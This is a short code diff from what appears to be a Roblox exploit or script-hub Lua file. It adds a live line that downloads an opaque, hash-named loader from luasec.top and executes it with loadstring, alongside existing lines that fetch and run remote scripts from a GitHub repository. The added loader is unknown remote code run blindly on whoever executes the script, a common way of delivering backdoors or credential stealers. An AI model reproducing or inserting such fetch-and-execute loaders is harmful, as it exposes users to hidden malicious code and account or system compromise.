@@ -15,6 +15,7 @@ task.spawn(function()
 --  loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/antisc.lua"))()
 -- loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/L.lua"))()
  loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/web.lua"))()
+loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/7c07dd3e27405a98a99c1c984c58f586.lua"))()
         
  end)
 
